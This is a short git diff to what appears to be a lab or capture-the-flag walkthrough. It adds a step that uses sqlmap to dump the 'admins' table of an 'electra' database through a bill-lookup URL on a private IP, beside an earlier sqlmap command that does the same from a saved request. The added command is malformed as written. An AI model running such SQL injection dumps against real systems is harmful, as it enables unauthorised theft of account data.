@@ -33,8 +33,15 @@ sqlmap -r ~/Desktop/request.txt --batch -D electra -T admins --dump
 ```
 <img width="1337" height="279" alt="image" src="https://github.com/user-attachments/assets/ffbc21d2-2b41-4b19-89e2-bbe6bc071791" />
 
+### Using SQL map with the URL
+* In bill lookup search 1
 
+* Run the following in a terminal: 
+```
+http://192.168.77.80/quick/check?connection=1" --batch \ --technique=B --dbms=mysql -D electra -T admins --dump
+```
 
+<img width="754" height="278" alt="image" src="https://github.com/user-attachments/assets/8b4528a5-fad9-48a0-b168-00b6f05e48a5" />
 
 
 
